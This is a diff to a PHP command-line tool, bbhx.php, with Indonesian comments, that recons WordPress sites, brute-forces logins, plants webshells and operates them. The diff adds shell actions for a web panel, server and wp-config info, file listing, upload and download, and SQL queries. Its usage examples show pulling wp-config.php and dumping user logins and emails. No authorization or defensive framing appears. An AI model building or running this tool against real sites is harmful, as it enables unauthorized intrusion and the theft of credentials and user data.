@@ -4,17 +4,18 @@
  *  =====================================
  *  Konsep: recon WordPress -> cari vuln -> masuk (brute / auth / vuln) -> bbhx (webshell)
  *
- *  Actions : scan | vuln | enum | brute | shell | cmd | exploit | selftest
+ *  Actions : scan | vuln | enum | brute | shell | cmd | panel | info | ls | pull | push | sql | exploit | selftest
  *
  *  Contoh:
  *    php bbhx.php -u http://site.com
  *    php bbhx.php -u http://site.com brute -U admin -P @wordlist.txt
  *    php bbhx.php -u http://site.com shell -U admin -P admin123
  *    php bbhx.php -u http://site.com cmd --cmd "whoami"
+ *    php bbhx.php -u http://site.com panel
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '2.8.0');
+define('BBHX_VERSION', '2.9.0');
 
 $G = [
     'color' => true,
@@ -55,7 +56,13 @@ function usage() {
     enum      Enumerasi mendalam: plugin+versi, theme, user, uploads
     brute     Brute force login (xmlrpc multicall / wp-login)
     shell     Cari & pasang webshell (plugin unauth / login+upload / editor)
-    cmd       Jalankan command lewat webshell      --cmd "id"
+    cmd       Jalankan command lewat webshell      --cmd "id" [--cwd DIR]
+    panel     URL panel web shell v2 (terminal, files, database, PHP, info)
+    info      Info server + wp-config lewat shell v2 (JSON diringkas)
+    ls        Listing folder remote                --dir DIR
+    pull      Download file remote                 --remote PATH [--out FILE]
+    push      Upload file lokal ke remote          --local FILE [--remote PATH]
+    sql       Query database via wp-config         --sql "SELECT ..."
     exploit   scan + shell sekaligus (auto)
     selftest  Tes internal tool
 
@@ -65,6 +72,12 @@ function usage() {
     -U, --user U1,U2      username (boleh @file.txt)
     -P, --pass P1,P2      password  (boleh @file.txt)
         --cmd CMD         command untuk action cmd
+        --cwd DIR         working dir untuk command (action cmd)
+        --sql QUERY       query SQL (action sql)
+        --dir DIR         folder remote (action ls; default: cwd shell)
+        --remote PATH     path file remote (pull: sumber; push: tujuan)
+        --local FILE      file lokal (action push)
+        --out FILE        file lokal hasil pull (default: nama file remote)
         --shell-name N    nama webshell (default: bbhx.php)
         --shell-url URL   pakai shell yang sudah ada
         --timeout N       timeout HTTP (default 20)
@@ -88,6 +101,9 @@ function usage() {
     php bbhx.php -u http://site.com brute -U admin -P @wordlist.txt
     php bbhx.php -u http://site.com shell -U admin -P admin123
     php bbhx.php -u http://site.com cmd --cmd "whoami"
+    php bbhx.php -u http://site.com panel
+    php bbhx.php -u http://site.com sql --sql "SELECT user_login,user_email FROM wp_users"
+    php bbhx.php -u http://site.com pull --remote /var/www/html/wp-config.php --out wp-config.php
     php bbhx.php -u http://site.com exploit -U admin -P admin123
 
 TXT;
@@ -98,13 +114,14 @@ function parse_args(array $argv) {
     $opts = [
         'url' => null, 'path' => '', 'action' => null,
         'cmd' => null, 'shell' => 'bbhx.php', 'shell_url' => null,
+        'cwd' => null, 'sql' => null, 'dir' => null, 'local' => null, 'remote' => null, 'out' => null,
         'users' => [], 'pass' => [],
         'timeout' => 20, 'ua' => '',
         'json' => false, 'color' => true, 'debug' => false, 'help' => false,
         'pe_max' => 150000, 'pe_conc' => 40, 'pe_time' => 180, 'pe_alt' => false,
         'ap_url' => null, 'wpr_url' => null,
     ];
-    $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'exploit', 'selftest'];
+    $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'panel', 'info', 'ls', 'pull', 'push', 'sql', 'exploit', 'selftest'];
     $i = 1; $n = count($argv);
     while ($i < $n) {
         $a = $argv[$i];
@@ -114,6 +131,12 @@ function parse_args(array $argv) {
         elseif ($a === '-U' || $a === '--user') { $opts['users'] = array_merge($opts['users'], arr($argv[++$i] ?? '')); }
         elseif ($a === '-P' || $a === '--pass') { $opts['pass'] = array_merge($opts['pass'], arr($argv[++$i] ?? '')); }
         elseif ($a === '--cmd') { $opts['cmd'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--cwd') { $opts['cwd'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--sql') { $opts['sql'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--dir') { $opts['dir'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--local') { $opts['local'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--remote') { $opts['remote'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--out') { $opts['out'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--shell-name') { $opts['shell'] = (string) ($argv[++$i] ?? 'bbhx.php'); }
         elseif ($a === '--shell-url') { $opts['shell_url'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--timeout') { $opts['timeout'] = (int) ($argv[++$i] ?? 20); }
@@ -162,6 +185,12 @@ try {
         case 'brute':    cmd_brute($h, $opts); break;
         case 'shell':    cmd_shell($h, $opts); break;
         case 'cmd':      cmd_cmd($h, $opts); break;
+        case 'panel':    cmd_panel($h, $opts); break;
+        case 'info':     cmd_info($h, $opts); break;
+        case 'ls':       cmd_ls($h, $opts); break;
+        case 'pull':     cmd_pull($h, $opts); break;
+        case 'push':     cmd_push($h, $opts); break;
+        case 'sql':      cmd_sql($h, $opts); break;
         case 'exploit':  cmd_exploit($h, $opts); break;
         case 'selftest': cmd_selftest(); break;
         default: usage(); exit(1);
